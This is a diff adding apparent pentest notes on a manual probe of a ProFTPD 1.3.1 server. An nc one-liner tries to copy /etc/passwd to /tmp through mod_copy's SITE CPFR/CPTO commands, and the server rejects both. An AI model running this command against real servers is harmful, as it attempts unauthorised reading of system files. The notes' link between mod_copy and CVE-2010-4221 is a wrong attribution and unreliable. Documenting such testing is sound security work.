@@ -1,0 +1,15 @@
+# Manual SITE CPFR/CPTO probe (ProFTPD 1.3.1)
+Command:
+```
+printf "USER service\nPASS service\nSITE CPFR /etc/passwd\nSITE CPTO /tmp/passwd.copy\nQUIT\n" | nc -nv 192.168.100.227 2121
+```
+Output:
+```
+220 ProFTPD 1.3.1 Server (Debian)
+331 Password required for service
+230 User service logged in
+500 'SITE CPFR' not understood
+500 'SITE CPTO' not understood
+221 Goodbye.
+```
+Conclusion: mod_copy directives are disabled, so the classic CVE-2010-4221 path is closed on this instance.
